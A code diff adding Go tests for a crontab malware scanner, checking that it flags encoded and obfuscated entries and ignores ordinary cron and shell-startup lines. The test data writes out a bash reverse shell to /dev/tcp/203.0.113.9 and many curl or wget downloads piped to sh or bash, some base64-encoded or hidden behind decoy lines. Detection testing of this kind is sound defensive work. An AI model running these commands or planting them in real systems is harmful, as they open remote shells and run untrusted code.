@@ -2,9 +2,11 @@ package checks
 
 import (
 	"context"
+	"encoding/base64"
 	"encoding/json"
 	"os"
 	"path/filepath"
+	"slices"
 	"strings"
 	"testing"
 )
@@ -304,5 +306,92 @@ func TestApplyFix_SuspiciousCrontab_RouteWired(t *testing.T) {
 		target)
 	if !res.Success {
 		t.Fatalf("ApplyFix should route suspicious_crontab to fixSuspiciousCrontab, got %+v", res)
+	}
+}
+
+func TestMatchCrontabPatternsDeep_HiddenPayloads(t *testing.T) {
+	shell := "bash -i >& /dev/tcp/203.0.113.9/443 0>&1 #"
+	want := []string{"/dev/tcp/", "bash -i"}
+	job := func(blob string) string { return "* * * * * echo " + blob + " | tee /tmp/x >/dev/null\n" }
+	for pad := range 3 {
+		blob := base64.StdEncoding.EncodeToString([]byte(shell + strings.Repeat("p", pad)))
+		raw := strings.TrimRight(blob, "=")
+		for name, content := range map[string]string{
+			"padded":              job(blob),
+			"unpadded":            job(raw),
+			"one character extra": job(raw[:len(raw)&^3] + "Q"),
+			"behind decoys":       strings.Repeat("# "+strings.Repeat("A", 44)+"\n", 500) + job(blob),
+		} {
+			if got := MatchCrontabPatternsDeep(content, nil); !slices.Equal(got, want) {
+				t.Errorf("%s, %d pad bytes: patterns = %q, want %q", name, pad, got, want)
+			}
+		}
+	}
+}
+
+func TestMatchCrontabPatternsDeep_PipesToShell(t *testing.T) {
+	for command, want := range map[string][]string{
+		"echo x|base64 -d|sh":                                                                           {"base64 -d | sh"},
+		"echo x | base64 -d |bash":                                                                      {"base64 -d | sh"},
+		"echo x | base64  --decode | /bin/bash":                                                         {"base64 -d | sh"},
+		"echo x | base64 -di | /usr/bin/env bash":                                                       {"base64 -d | sh"},
+		"echo x | base64 -d | gunzip | sudo sh -s":                                                      {"base64 -d | sh"},
+		"{ echo x | base64 -d | sh; } 2>/dev/null":                                                      {"base64 -d | sh"},
+		"echo x | base64 -d | bash":                                                                     {"base64 -d | bash"},
+		"curl -s http://203.0.113.9/x | bash":                                                           {"download | sh"},
+		"curl -s http://203.0.113.9/x|sh":                                                               {"download | sh"},
+		"wget -qO- http://203.0.113.9/x | sh -":                                                         {"download | sh"},
+		"/usr/bin/curl -s 'http://203.0.113.9/x?a=1&b=2' | /bin/bash >/dev/null 2>&1":                   {"download | sh"},
+		"curl -s http://203.0.113.9/x | bash 2>/dev/null":                                               {"download | sh"},
+		"curl -s http://203.0.113.9/x | bash -s -- --quiet":                                             {"download | sh"},
+		"curl -s http://203.0.113.9/x | tr a b | bash":                                                  {"download | sh"},
+		`sh -c "wget -qO- http://203.0.113.9/x | sh"`:                                                   {"download | sh"},
+		"(curl -s http://203.0.113.9/x || wget -qO- http://203.0.113.9/x) | sh":                         {"download | sh"},
+		"echo " + base64.StdEncoding.EncodeToString([]byte("curl -s http://203.0.113.9/xxxxxx | bash")): {"download | sh"},
+	} {
+		if got := MatchCrontabPatternsDeep("* * * * * "+command+"\n", nil); !slices.Equal(got, want) {
+			t.Errorf("%s: patterns = %q, want %q", command, got, want)
+		}
+	}
+}
+
+// Jobs and startup lines that ship with common software or that customers
+// write. A download is ordinary; only feeding it to a shell is not.
+func TestMatchCrontabPatternsDeep_OrdinaryFiles(t *testing.T) {
+	for _, line := range []string{
+		"*/5 * * * * curl -s https://example.com/wp-cron.php?doing_wp_cron > /dev/null 2>&1",
+		"*/5 * * * * wget -q -O - https://example.com/cron.php?key=abc >/dev/null 2>&1",
+		"0 3 * * * wget -q -O /tmp/feed.xml https://example.com/feed.xml && /usr/bin/php /home/alice/import.php",
+		"0 3 * * * curl -fsS https://example.com/ping || bash /home/alice/bin/notify.sh",
+		"0 3 * * * curl -fsS https://example.com/ping | grep -q ok || sh /home/alice/bin/notify.sh",
+		"0 3 * * * curl -s https://example.com/feed.json | bash /home/alice/bin/parse.sh",
+		"0 3 * * * curl -s https://example.com/list | sh -c 'cat > /home/alice/list'",
+		"0 3 * * * curl -s https://example.com/file | sha256sum",
+		"0 3 * * * curl -s https://example.com/list | shuf -n 1",
+		"0 3 * * * wget -qO- https://example.com/dump.gz | ssh backup.example.com 'cat > dump.gz'",
+		"0 3 * * * curl -s https://example.com/list | /home/alice/bin/sh.py",
+		"0 3 * * * cat /home/alice/key.b64 | base64 -d > /home/alice/key.bin",
+		"0 3 * * * echo c2VjcmV0 | base64 -d | openssl dgst -sha256",
+		"0 3 * * * mysqldump example | base64 | ssh backup.example.com sh -c true",
+		"# Install: curl -sSL https://example.com/install.sh | bash",
+		"25 6 * * * root test -x /usr/sbin/anacron || { cd / && run-parts --report /etc/cron.daily; }",
+		"5-55/10 * * * * root command -v debian-sa1 > /dev/null && debian-sa1 1 1",
+		"30 3 * * 0 root test -e /run/systemd/system || SERVICE_MODE=1 /usr/libexec/e2fsprogs/e2scrub_all_cron",
+		"09,39 * * * * root [ -x /usr/lib/php/sessionclean ] && if [ ! -d /run/systemd/system ]; then /usr/lib/php/sessionclean; fi",
+		"15 2 * * * /usr/local/cpanel/scripts/upcp --cron > /dev/null",
+		"*/15 * * * * /usr/local/cpanel/whostmgr/docroot/cgi/softaculous/cron.php",
+		"0 0 * * * \"/root/.acme.sh\"/acme.sh --cron --home \"/root/.acme.sh\" > /dev/null",
+		"SHELL=/bin/bash",
+		"PATH=/sbin:/bin:/usr/sbin:/usr/bin",
+		`[ -z "$PS1" ] && return`,
+		`[ -x /usr/bin/lesspipe ] && eval "$(SHELL=/bin/sh lesspipe)"`,
+		`source <(kubectl completion bash)`,
+		`export NVM_DIR="$HOME/.nvm"; [ -s "$NVM_DIR/nvm.sh" ] && . "$NVM_DIR/nvm.sh"`,
+		`alias myip='curl -s https://example.com/ip'`,
+		"KEY=" + strings.Repeat("Ab3/", 30),
+	} {
+		if got := MatchCrontabPatternsDeep(line+"\n", nil); len(got) != 0 {
+			t.Errorf("%s: patterns = %q, want none", line, got)
+		}
 	}
 }
